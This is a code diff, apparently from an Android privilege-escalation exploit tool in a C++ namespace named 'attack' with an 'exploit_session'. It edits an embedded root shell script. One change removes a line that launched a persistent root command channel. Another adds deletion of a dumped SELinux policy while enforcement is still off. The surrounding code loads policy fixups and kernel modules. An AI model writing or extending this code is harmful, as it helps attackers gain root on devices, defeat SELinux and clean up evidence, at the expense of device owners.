@@ -9,7 +9,10 @@
 #include "attack/ops.hpp"
 #include "support/fatal_error.hpp"
 
+#include "kernel/target.h"
+#include "profile/accessors.hpp"
 #include "session/exploit_session.hpp"
+#include "session/runtime_config.h"
 
 #include <algorithm>
 #include <array>
@@ -18,6 +21,8 @@
 #include <linux/perf_event.h>
 #include <sys/ioctl.h>
 #include <sys/mman.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
 #include <sys/utsname.h>
 
 namespace lsprivilege::attack {
@@ -236,10 +241,6 @@ namespace lsprivilege::attack {
         int32_t n = snprintf(
             script.data(), script.size(),
             "#!/system/bin/sh\n"
-            /* GsRoot: start the persistent root command channel before any of
-             * the manager late-load steps, so the app has a shell even when no
-             * KernelSU manager is installed. */
-            "sh /data/local/tmp/gsroot_bootstrap.sh 2>/dev/null\n"
             "HOME_DIR='%s'\n"
             "LOG='%s'\n"
             "SAFE_MODE=%d\n"
@@ -394,6 +395,9 @@ namespace lsprivilege::attack {
             "  sleep 2\n"
             "done\n"
             "echo \"[*] policy fixup rc=$FIXUP_RC\" >>\"$LOG\"\n"
+            "# Drop the policy dump while still permissive: the exit trap runs\n"
+            "# after enforcing is restored, where the kernel domain cannot unlink.\n"
+            "rm -f \"$POLICY\" 2>/dev/null\n"
             "if [ \"$FIXUP_RC\" -eq 0 ]; then\n"
             "# load_policy ok: late-load (module init re-enforces); already-loaded restores below\n"
             "if grep -q \"^${MOD_NAME}[[:space:]]\" /proc/modules 2>/dev/null; then\n"
